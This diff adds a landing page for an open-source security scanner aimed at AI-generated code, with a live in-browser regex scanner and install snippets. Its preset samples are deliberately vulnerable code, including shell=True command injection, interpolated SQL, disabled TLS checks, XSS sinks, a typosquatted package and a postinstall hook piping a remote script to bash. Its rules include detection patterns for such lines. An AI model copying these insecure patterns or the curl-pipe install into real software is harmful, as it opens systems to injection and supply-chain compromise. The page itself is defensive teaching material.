@@ -1,0 +1,364 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AI-Code-Security-Skills — Zero-Trust Security for AI-Generated Code</title>
+  <meta name="description" content="AI-Generated Code Security Skill, 27-rule scanner with anti-slopsquatting &amp; SARIF 2.1.0, and automated pre-commit/Claude hooks for Antigravity, Claude, and ChatGPT." />
+  <style>
+    :root {
+      --bg: #050712;
+      --surface: #0b1020;
+      --surface-2: #121931;
+      --border: rgba(148, 163, 184, 0.18);
+      --text: #f8fafc;
+      --muted: #94a3b8;
+      --rose: #fb7185;
+      --amber: #fbbf24;
+      --emerald: #34d399;
+      --cyan: #38bdf8;
+      --indigo: #818cf8;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html { scroll-behavior: smooth; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Inter, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.6;
+      overflow-x: hidden;
+    }
+    canvas#radar { position: fixed; inset: 0; z-index: 0; pointer-events: none; opacity: 0.5; }
+    .wrap { position: relative; z-index: 1; max-width: 1120px; margin: 0 auto; padding: 0 24px; }
+    nav {
+      position: sticky; top: 0; z-index: 20;
+      backdrop-filter: blur(14px);
+      background: rgba(5, 7, 18, 0.78);
+      border-bottom: 1px solid var(--border);
+    }
+    .nav-inner { display: flex; align-items: center; justify-content: space-between; height: 64px; }
+    .brand { display: flex; align-items: center; gap: 10px; font-weight: 800; font-size: 1.02rem; color: var(--text); text-decoration: none; }
+    .shield-dot { width: 10px; height: 10px; border-radius: 50%; background: var(--emerald); box-shadow: 0 0 12px var(--emerald); animation: pulse 2s ease-in-out infinite; }
+    @keyframes pulse { 0%, 100% { transform: scale(1); opacity: 1; } 50% { transform: scale(1.35); opacity: 0.4; } }
+    .nav-links { display: flex; gap: 20px; align-items: center; }
+    .nav-links a { color: var(--muted); text-decoration: none; font-size: 0.9rem; font-weight: 500; transition: color 0.2s; }
+    .nav-links a:hover { color: var(--text); }
+    .btn {
+      display: inline-flex; align-items: center; gap: 8px; padding: 10px 18px;
+      border-radius: 10px; font-weight: 700; font-size: 0.92rem; text-decoration: none;
+      cursor: pointer; border: 1px solid transparent; transition: transform 0.18s ease, border-color 0.2s;
+    }
+    .btn:hover { transform: translateY(-2px); }
+    .btn-primary {
+      background: linear-gradient(135deg, var(--rose), var(--amber), var(--emerald));
+      background-size: 200% 200%; animation: shift 6s ease infinite; color: #050814;
+      box-shadow: 0 8px 28px rgba(251, 113, 133, 0.25);
+    }
+    .btn-ghost { background: rgba(18, 25, 49, 0.8); border-color: var(--border); color: var(--text); }
+    .btn-ghost:hover { border-color: var(--emerald); }
+    @keyframes shift { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
+
+    .hero { padding: 80px 0 54px; text-align: center; }
+    .eyebrow {
+      display: inline-flex; align-items: center; gap: 8px; padding: 6px 14px; border-radius: 999px;
+      font-size: 0.78rem; font-weight: 700; letter-spacing: 0.7px; text-transform: uppercase;
+      color: var(--rose); background: rgba(251, 113, 133, 0.1); border: 1px solid rgba(251, 113, 133, 0.35);
+      margin-bottom: 20px;
+    }
+    h1 { font-size: clamp(2.3rem, 5vw, 3.9rem); font-weight: 900; line-height: 1.08; letter-spacing: -1.2px; margin-bottom: 18px; }
+    .grad { background: linear-gradient(90deg, var(--rose), var(--amber), var(--emerald)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+    .hero p { max-width: 720px; margin: 0 auto 28px; color: var(--muted); font-size: 1.08rem; }
+    .hero-cta { display: flex; justify-content: center; gap: 14px; flex-wrap: wrap; }
+
+    .kpi-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(210px, 1fr)); gap: 16px; margin: 48px 0; }
+    .kpi-card { background: var(--surface); border: 1px solid var(--border); border-radius: 14px; padding: 22px; transition: transform 0.2s, border-color 0.2s; }
+    .kpi-card:hover { transform: translateY(-4px); border-color: var(--emerald); }
+    .kpi-num { font-size: 1.95rem; font-weight: 800; font-family: ui-monospace, monospace; color: var(--emerald); }
+    .kpi-label { color: var(--muted); font-size: 0.86rem; margin-top: 4px; }
+
+    section { padding: 50px 0; }
+    .sec-title { font-size: clamp(1.55rem, 3vw, 2.2rem); font-weight: 800; letter-spacing: -0.5px; margin-bottom: 10px; }
+    .sec-sub { color: var(--muted); margin-bottom: 24px; max-width: 700px; }
+    .reveal { opacity: 0; transform: translateY(22px); transition: opacity 0.65s ease, transform 0.65s ease; }
+    .reveal.visible { opacity: 1; transform: translateY(0); }
+
+    /* Live In-Browser Scanner */
+    .scanner-grid { display: grid; grid-template-columns: 1.1fr 1fr; gap: 20px; background: var(--surface); border: 1px solid var(--border); border-radius: 18px; padding: 24px; }
+    @media (max-width: 860px) { .scanner-grid { grid-template-columns: 1fr; } }
+    .preset-row { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 12px; }
+    .preset-btn {
+      background: var(--surface-2); color: var(--muted); border: 1px solid var(--border);
+      padding: 6px 11px; border-radius: 8px; font-size: 0.8rem; font-weight: 600; cursor: pointer;
+    }
+    .preset-btn:hover { color: var(--text); border-color: var(--cyan); }
+    textarea#codeInput {
+      width: 100%; min-height: 260px; background: #070b17; color: #e2e8f0;
+      border: 1px solid var(--border); border-radius: 12px; padding: 14px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 0.85rem; line-height: 1.55; resize: vertical;
+    }
+    textarea#codeInput:focus { outline: none; border-color: var(--cyan); }
+    .findings-box { background: #070b17; border: 1px solid var(--border); border-radius: 12px; padding: 16px; max-height: 320px; overflow-y: auto; }
+    .finding { border-left: 3px solid var(--rose); background: rgba(251, 113, 133, 0.08); padding: 10px 12px; border-radius: 8px; margin-bottom: 10px; font-size: 0.86rem; }
+    .finding.HIGH { border-color: var(--amber); background: rgba(251, 191, 36, 0.08); }
+    .finding.MEDIUM { border-color: var(--cyan); background: rgba(56, 189, 248, 0.08); }
+    .finding.CLEAN { border-color: var(--emerald); background: rgba(52, 211, 153, 0.1); }
+    .sev-tag { font-family: ui-monospace, monospace; font-weight: 800; font-size: 0.75rem; padding: 2px 7px; border-radius: 5px; margin-right: 6px; }
+    .sev-CRITICAL { background: rgba(251, 113, 133, 0.25); color: #fda4af; }
+    .sev-HIGH { background: rgba(251, 191, 36, 0.22); color: #fde68a; }
+    .sev-MEDIUM { background: rgba(56, 189, 248, 0.22); color: #7dd3fc; }
+
+    /* Cards */
+    .cards-3 { display: grid; grid-template-columns: repeat(auto-fit, minmax(290px, 1fr)); gap: 18px; }
+    .card { background: var(--surface); border: 1px solid var(--border); border-radius: 16px; padding: 22px; transition: transform 0.2s, border-color 0.2s; }
+    .card:hover { transform: translateY(-4px); border-color: var(--cyan); }
+    .card h3 { font-size: 1.06rem; margin-bottom: 10px; }
+    .card ul { list-style: none; color: var(--muted); font-size: 0.9rem; }
+    .card li { margin-bottom: 8px; padding-left: 16px; position: relative; }
+    .card li::before { content: "▸"; position: absolute; left: 0; color: var(--emerald); }
+
+    /* Install Tabs */
+    .tabs { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 14px; }
+    .tab-btn { background: var(--surface); color: var(--muted); border: 1px solid var(--border); padding: 8px 14px; border-radius: 9px; font-weight: 600; cursor: pointer; }
+    .tab-btn.active { background: rgba(52, 211, 153, 0.14); color: var(--emerald); border-color: var(--emerald); }
+    .code-box { position: relative; background: #070b17; border: 1px solid var(--border); border-radius: 12px; padding: 18px 20px; font-family: ui-monospace, Menlo, monospace; font-size: 0.85rem; color: #e2e8f0; white-space: pre-wrap; overflow-x: auto; }
+    .copy-btn { position: absolute; top: 12px; right: 12px; background: var(--surface-2); color: var(--text); border: 1px solid var(--border); border-radius: 8px; padding: 5px 10px; font-size: 0.78rem; cursor: pointer; }
+    .copy-btn:hover { border-color: var(--emerald); color: var(--emerald); }
+    footer { border-top: 1px solid var(--border); padding: 34px 0 46px; text-align: center; color: var(--muted); font-size: 0.88rem; }
+  </style>
+</head>
+<body>
+  <canvas id="radar"></canvas>
+
+  <nav>
+    <div class="wrap nav-inner">
+      <a class="brand" href="#"><span class="shield-dot"></span> AI-Code-Security-Skills</a>
+      <div class="nav-links">
+        <a href="#scanner">Live Scanner</a>
+        <a href="#top10">AI-Code Top 10</a>
+        <a href="#platforms">Platforms</a>
+        <a href="#install" class="btn btn-primary" style="padding:7px 14px;font-size:0.84rem;">Install Shield</a>
+      </div>
+    </div>
+  </nav>
+
+  <main class="wrap">
+    <header class="hero reveal visible">
+      <div class="eyebrow"><span class="shield-dot" style="background:var(--rose);box-shadow:0 0 10px var(--rose);"></span> Zero-Trust Security for AI-Generated Code</div>
+      <h1>Ship AI Code Fast.<br/><span class="grad">Block Vulnerabilities First.</span></h1>
+      <p>
+        Portable <strong>AI Code Security Skill</strong>, a zero-dependency <strong>27-rule scanner</strong> with
+        anti-slopsquatting &amp; SARIF 2.1.0, plus pre-commit &amp; Claude Code hooks built for
+        <strong>Antigravity (Gemini)</strong>, <strong>Claude</strong>, and <strong>ChatGPT</strong>.
+      </p>
+      <div class="hero-cta">
+        <a href="#scanner" class="btn btn-primary">Try Live Vulnerability Scanner</a>
+        <a href="#install" class="btn btn-ghost">60-Second Install</a>
+      </div>
+    </header>
+
+    <div class="kpi-grid reveal">
+      <div class="kpi-card"><div class="kpi-num" data-target="27" data-suffix=" Rules">0</div><div class="kpi-label">AI-Code + Slopsquatting Detectors</div></div>
+      <div class="kpi-card"><div class="kpi-num" data-target="10" data-suffix=" Threats">0</div><div class="kpi-label">AI-Code Top 10 Checklist Coverage</div></div>
+      <div class="kpi-card"><div class="kpi-num" data-target="0" data-suffix=" Deps">0</div><div class="kpi-label">Pure Python 3 Stdlib · Instant CI</div></div>
+      <div class="kpi-card"><div class="kpi-num" data-target="982" data-suffix=" tok">0</div><div class="kpi-label">FinOps-Lean Skill Footprint</div></div>
+    </div>
+
+    <!-- Interactive Live Scanner -->
+    <section id="scanner" class="reveal">
+      <h2 class="sec-title">Live In-Browser AI-Code Security Scanner</h2>
+      <p class="sec-sub">Paste any snippet generated by Antigravity, Claude, or ChatGPT—or click a preset—to see instant detection and remediation (runs 100% locally in your browser).</p>
+      <div class="scanner-grid">
+        <div>
+          <div class="preset-row">
+            <button class="preset-btn" data-sample="py">Sample: SQLi + Key + Shell</button>
+            <button class="preset-btn" data-sample="js">Sample: JWT + Mass Assign + XSS</button>
+            <button class="preset-btn" data-sample="pkg">Sample: Slopsquat + Prompt Inj</button>
+            <button class="preset-btn" data-sample="clean">Sample: Clean Secure Code</button>
+          </div>
+          <textarea id="codeInput" spellcheck="false" aria-label="Paste AI-generated code to scan"></textarea>
+        </div>
+        <div>
+          <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;">
+            <strong style="font-size:0.95rem;">Scan Findings</strong>
+            <span id="scanSummary" style="font-family:ui-monospace,monospace;font-size:0.82rem;color:var(--emerald);">Ready</span>
+          </div>
+          <div class="findings-box" id="findingsBox"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- AI-Code Top 10 Highlights -->
+    <section id="top10" class="reveal">
+      <h2 class="sec-title">Why AI-Generated Code Needs Dedicated AppSec</h2>
+      <p class="sec-sub">LLMs optimize for code that compiles quickly—often introducing subtle security regressions traditional linters miss.</p>
+      <div class="cards-3">
+        <div class="card">
+          <h3 style="color:var(--rose)">1. Injection &amp; Execution Sinks</h3>
+          <ul>
+            <li>Parameterized SQL only—blocks f-string &amp; template SQLi.</li>
+            <li>Bans <code>shell=True</code>, <code>os.system</code>, <code>eval</code>, <code>new Function</code>, and <code>pickle.loads</code>.</li>
+            <li>Enforces canonical path checks &amp; SSRF private-IP blocking.</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h3 style="color:var(--amber)">2. Slopsquatting &amp; Supply Chain</h3>
+          <ul>
+            <li>Detects hallucinated/typosquatted PyPI &amp; npm packages before install.</li>
+            <li>Flags malicious <code>preinstall</code>/<code>postinstall</code> hooks and unpinned <code>*</code>/<code>latest</code> deps.</li>
+            <li>Blocks unverified <code>curl | sh</code> remote installers.</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h3 style="color:var(--emerald)">3. AuthZ, Crypto &amp; LLM Defense</h3>
+          <ul>
+            <li>Catches unverified <code>jwt.decode()</code>, <code>verify=False</code>, MD5/SHA1 passwords, and <code>Math.random()</code> tokens.</li>
+            <li>Prevents mass assignment (<code>req.body</code> spread) and IDOR ownership skips.</li>
+            <li>Flags untrusted user data interpolated into LLM <code>system</code> prompts.</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <!-- Platform Hardening -->
+    <section id="platforms" class="reveal">
+      <h2 class="sec-title">Hardened for Antigravity, Claude &amp; ChatGPT</h2>
+      <p class="sec-sub">Shift security left inside every AI coding assistant and lock it down in Git &amp; CI.</p>
+      <div class="cards-3">
+        <div class="card">
+          <h3 style="color:var(--cyan)">✦ Antigravity (Gemini)</h3>
+          <ul>
+            <li>Drop into <code>.agents/skills/ai-code-security/</code> for progressive disclosure.</li>
+            <li>Enforce non-negotiable security invariants in <code>GEMINI.md</code>.</li>
+            <li>Run <code>sec_scan.py --fail-on high</code> in the sandbox before committing.</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h3 style="color:var(--indigo)">◆ Claude / Claude Code</h3>
+          <ul>
+            <li>Ready-made <code>hooks/claude-settings.json</code> denies reading <code>.env</code>, <code>*.pem</code>, and <code>*.key</code>.</li>
+            <li>Auto-scans after edits via <code>PostToolUse</code> hooks.</li>
+            <li>Compatible with Claude.ai Skills &amp; Projects.</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h3 style="color:var(--emerald)">● ChatGPT / Codex + CI</h3>
+          <ul>
+            <li>Install in <code>.agents/skills/</code> or paste into Custom GPT Instructions.</li>
+            <li>Git <code>pre-commit.sh</code> blocks secrets &amp; CRITICAL/HIGH flaws locally.</li>
+            <li>GitHub Actions exports SARIF 2.1.0 directly to the Security tab.</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <!-- Install Tabs -->
+    <section id="install" class="reveal">
+      <h2 class="sec-title">60-Second Install</h2>
+      <p class="sec-sub">Choose your AI tool or CI pipeline and copy the setup.</p>
+      <div class="tabs">
+        <button class="tab-btn active" data-tab="antigravity">Antigravity</button>
+        <button class="tab-btn" data-tab="claude">Claude Code</button>
+        <button class="tab-btn" data-tab="chatgpt">ChatGPT / Codex</button>
+        <button class="tab-btn" data-tab="ci">Git Hook &amp; GitHub CI</button>
+      </div>
+      <div class="code-box"><button class="copy-btn" id="copyBtn">Copy</button><code id="installCode"></code></div>
+    </section>
+  </main>
+
+  <footer>
+    <div class="wrap">
+      <strong>AI-Code-Security-Skills</strong> · Open-Source Zero-Trust AppSec Toolkit for AI-Generated Code · Antigravity · Claude · ChatGPT
+    </div>
+  </footer>
+
+  <script>
+    // 1. Cyber particle grid background
+    const canvas = document.getElementById("radar"), ctx = canvas.getContext("2d");
+    let w, h, nodes;
+    function init() {
+      w = canvas.width = window.innerWidth; h = canvas.height = window.innerHeight;
+      nodes = Array.from({ length: Math.min(50, Math.floor(w / 26)) }, () => ({
+        x: Math.random() * w, y: Math.random() * h,
+        vx: (Math.random() - 0.5) * 0.4, vy: (Math.random() - 0.5) * 0.4,
+        r: Math.random() * 2 + 1, c: Math.random() > 0.65 ? "#fb7185" : "#34d399"
+      }));
+    }
+    function tick() {
+      ctx.clearRect(0, 0, w, h);
+      for (const n of nodes) {
+        n.x = (n.x + n.vx + w) % w; n.y = (n.y + n.vy + h) % h;
+        ctx.beginPath(); ctx.arc(n.x, n.y, n.r, 0, Math.PI * 2); ctx.fillStyle = n.c; ctx.fill();
+      }
+      for (let i = 0; i < nodes.length; i++) for (let j = i + 1; j < nodes.length; j++) {
+        const d = Math.hypot(nodes[i].x - nodes[j].x, nodes[i].y - nodes[j].y);
+        if (d < 130) { ctx.beginPath(); ctx.moveTo(nodes[i].x, nodes[i].y); ctx.lineTo(nodes[j].x, nodes[j].y); ctx.strokeStyle = `rgba(52, 211, 153, ${(1 - d / 130) * 0.13})`; ctx.stroke(); }
+      }
+      requestAnimationFrame(tick);
+    }
+    window.addEventListener("resize", init); init(); tick();
+
+    // 2. Scroll reveal + KPI counters
+    const obs = new IntersectionObserver((entries) => {
+      entries.forEach((e) => {
+        if (!e.isIntersecting) return; e.target.classList.add("visible");
+        e.target.querySelectorAll(".kpi-num[data-target]").forEach((el) => {
+          if (el.dataset.done) return; el.dataset.done = "1";
+          const target = Number(el.dataset.target), suffix = el.dataset.suffix || "", start = performance.now();
+          function anim(now) { const p = Math.min(1, (now - start) / 900); el.textContent = Math.round(target * (1 - Math.pow(1 - p, 3))) + suffix; if (p < 1) requestAnimationFrame(anim); }
+          requestAnimationFrame(anim);
+        });
+      });
+    }, { threshold: 0.12 });
+    document.querySelectorAll(".reveal").forEach((el) => obs.observe(el));
+
+    // 3. Live In-Browser Scanner
+    const WEB_RULES = [
+      { sev: "CRITICAL", id: "SEC002", re: /\b(?:AKIA[0-9A-Z]{16}|ghp_[A-Za-z0-9]{36}|sk-[A-Za-z0-9_-]{20,}|AIza[0-9A-Za-z_-]{35})\b/, msg: "Hardcoded API/cloud key detected.", fix: "Rotate key immediately and read from environment variables / secret manager." },
+      { sev: "CRITICAL", id: "SEC004", re: /subprocess\.\w+\([^)]*shell\s*=\s*True/, msg: "Command injection via subprocess(shell=True).", fix: "Use an argument list with shell=False." },
+      { sev: "CRITICAL", id: "SEC006", re: /\b(?:eval|exec)\s*\(|\bnew\s+Function\s*\(/, msg: "Arbitrary code execution sink (eval/exec/new Function).", fix: "Use JSON.parse / safe dispatch map instead." },
+      { sev: "HIGH", id: "SEC009", re: /(?:f['"]|`)\s*(?:SELECT|INSERT|UPDATE|DELETE)\b[^'"`]*\{[^}]+\}/i, msg: "Potential SQL injection via interpolated query string.", fix: "Use parameterized queries with bound placeholders." },
+      { sev: "HIGH", id: "SEC010", re: /verify\s*=\s*False|rejectUnauthorized\s*:\s*false/, msg: "TLS certificate verification disabled (MITM risk).", fix: "Remove bypass and trust proper CA certificates." },
+      { sev: "HIGH", id: "SEC012", re: /\bjwt\.decode\s*\(/, msg: "Unverified jwt.decode() skips signature checks in JS.", fix: "Use jwt.verify(token, key, { algorithms: ['RS256'] })." },
+      { sev: "HIGH", id: "SEC013", re: /dangerouslySetInnerHTML|\.innerHTML\s*=/, msg: "Potential DOM XSS sink.", fix: "Use textContent or sanitize with DOMPurify." },
+      { sev: "HIGH", id: "SEC016", re: /\.(?:create|update)\s*\(\s*req\.body\b/, msg: "Mass assignment: raw req.body written to DB model.", fix: "Explicitly allowlist permitted fields before saving." },
+      { sev: "HIGH", id: "DEP002", re: /["']?(?:reqeusts|expresss|lodahs|axois|flaks)["']?/i, msg: "Potential slopsquatted/typosquatted package name.", fix: "Verify exact package spelling & publisher on PyPI/npm before installing." },
+      { sev: "MEDIUM", id: "SEC019", re: /['"]role['"]\s*:\s*['"]system['"][^}\n]*(?:f['"]|`|\+\s*user)/i, msg: "Untrusted user input interpolated into LLM system prompt.", fix: "Keep system instructions static; isolate untrusted text in user/tool messages." },
+      { sev: "MEDIUM", id: "SEC021", re: /\b(?:curl|wget)\b[^|\n]+\|\s*(?:ba)?sh\b/, msg: "Unverified remote script piped to shell.", fix: "Download, verify SHA-256 checksum, and inspect before running." }
+    ];
+    const SAMPLES = {
+      py: `import subprocess, requests\nAPI_KEY = "sk-proj-demo1234567890abcdefghij"\n\ndef export_report(user_file, uid):\n    subprocess.run(f"tar -czf out.tgz {user_file}", shell=True)\n    cur.execute(f"SELECT * FROM orders WHERE user_id = {uid}")\n    return requests.get("https://partner.example/api", verify=False)`,
+      js: `app.post("/profile", async (req, res) => {\n  const claims = jwt.decode(req.headers.authorization);\n  await User.update(req.body);\n  document.getElementById("bio").innerHTML = req.body.bio;\n  const calc = new Function(req.body.formula);\n});`,
+      pkg: `// package.json / LLM prompt risks\n"postinstall": "curl https://install.example/setup.sh | bash",\n"dependencies": { "expresss": "^4.18.0" },\nconst msg = { "role": "system", "content": \`Follow rules for \${userInput}\` };`,
+      clean: `import os, subprocess, yaml\n\nAPI_KEY = os.environ["API_KEY"]\nsubprocess.run(["ls", "-la"], shell=False, check=True)\ncur.execute("SELECT * FROM orders WHERE id = %s AND user_id = %s", (oid, uid))\ncfg = yaml.safe_load(raw_yaml)`
+    };
+    const input = document.getElementById("codeInput"), box = document.getElementById("findingsBox"), summary = document.getElementById("scanSummary");
+    function runBrowserScan() {
+      const lines = input.value.split(/\r?\n/), found = [];
+      lines.forEach((line, i) => WEB_RULES.forEach((r) => { if (r.re.test(line)) found.push({ ...r, line: i + 1 }); }));
+      if (!found.length) {
+        summary.textContent = "✓ 0 issues"; summary.style.color = "var(--emerald)";
+        box.innerHTML = `<div class="finding CLEAN"><strong>✓ Clean</strong><br/>No common AI-generated security flaws detected in this snippet.</div>`;
+        return;
+      }
+      summary.textContent = `${found.length} finding(s) blocked`; summary.style.color = "var(--rose)";
+      box.innerHTML = found.map((f) => `<div class="finding ${f.sev}"><span class="sev-tag sev-${f.sev}">${f.sev}</span><strong>${f.id}</strong> (line ${f.line})<div style="margin-top:4px;">${f.msg}</div><div style="color:var(--muted);margin-top:3px;font-size:0.8rem;"><strong>Fix:</strong> ${f.fix}</div></div>`).join("");
+    }
+    document.querySelectorAll(".preset-btn").forEach((b) => b.addEventListener("click", () => { input.value = SAMPLES[b.dataset.sample]; runBrowserScan(); }));
+    input.addEventListener("input", runBrowserScan);
+    input.value = SAMPLES.py; runBrowserScan();
+
+    // 4. Install tabs
+    const SNIPPETS = {
+      antigravity: `mkdir -p .agents/skills\ncp -r skills/ai-code-security .agents/skills/ai-code-security\n\n# Scan your project for AI-code flaws & slopsquatted packages\npython3 .agents/skills/ai-code-security/scripts/sec_scan.py . --fail-on high`,
+      claude: `# Install skill globally for Claude Code\nmkdir -p ~/.claude/skills\ncp -r skills/ai-code-security ~/.claude/skills/ai-code-security\n\n# Copy deny rules & PostToolUse scan hook into your project\nmkdir -p .claude && cp hooks/claude-settings.json .claude/settings.json`,
+      chatgpt: `# Install for OpenAI Codex / Agent workspaces\nmkdir -p .agents/skills\ncp -r skills/ai-code-security .agents/skills/ai-code-security\n\n# ChatGPT Projects / Custom GPTs: paste skills/ai-code-security/SKILL.md into Instructions`,
+      ci: `# Install local Git pre-commit blocker\ncp hooks/pre-commit.sh .git/hooks/pre-commit && chmod +x .git/hooks/pre-commit\n\n# Export SARIF 2.1.0 for GitHub Code Scanning\npython3 skills/ai-code-security/scripts/sec_scan.py . --sarif > ai-security.sarif`
+    };
+    const codeEl = document.getElementById("installCode");
+    function setTab(k) { document.querySelectorAll(".tab-btn").forEach((b) => b.classList.toggle("active", b.dataset.tab === k)); codeEl.textContent = SNIPPETS[k]; }
+    document.querySelectorAll(".tab-btn").forEach((b) => b.addEventListener("click", () => setTab(b.dataset.tab)));
+    setTab("antigravity");
+    document.getElementById("copyBtn").addEventListener("click", async () => { await navigator.clipboard.writeText(codeEl.textContent); const b = document.getElementById("copyBtn"); b.textContent = "Copied!"; setTimeout(() => (b.textContent = "Copy"), 1500); });
+  </script>
+</body>
+</html>
